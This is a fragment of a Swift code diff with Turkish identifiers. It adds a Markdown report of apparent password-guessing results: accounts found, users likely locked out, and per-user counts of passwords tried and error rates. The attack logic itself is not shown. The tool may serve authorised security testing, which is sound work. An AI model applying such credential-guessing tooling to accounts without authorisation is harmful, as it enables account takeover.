+            satirlar.append("_Bulunan hesap yok._")
+        } else {
+            for b in bulunanlar { satirlar.append("- `\(b)`") }
+        }
+        satirlar.append("")
+
+        let supheliler = supheliKilitliKullanicilar()
+        if !supheliler.isEmpty {
+            satirlar.append("## ⚠️ Muhtemelen Kilitli/Hatalı Kullanıcılar")
+            satirlar.append("Bu kullanıcılar neredeyse hiç başarılı olmayan, çoğunlukla hata/zaman aşımı alan hesaplar:")
+            for s in supheliler { satirlar.append("- `\(s)`") }
+            satirlar.append("")
+        }
+
+        satirlar.append("## Kullanıcı Bazlı Özet")
+        satirlar.append("")
+        satirlar.append("| Kullanıcı | Denenen | Hata Oranı | Bulundu mu |")
+        satirlar.append("|---|---|---|---|")
+        for ist in kullaniciIstatistikleri() {
+            let yuzde = Int(ist.hataOrani * 100)
+            let bulunduIsaret = ist.bulunduMu ? "✅" : "—"
+            satirlar.append("| \(ist.kullanici) | \(ist.denenenSifreSayisi) | %\(yuzde) | \(bulunduIsaret) |")
+        }
+
+        if let uyari = uyari {
+            satirlar.append("")
+            satirlar.append("## Uyarılar")
+            satirlar.append(uyari)
+        }
+
+        return satirlar.joined(separator: "\n")
     }
 
     func metniGeciciDosyayaYaz(_ icerik: String, dosyaAdi: String) -> URL? {
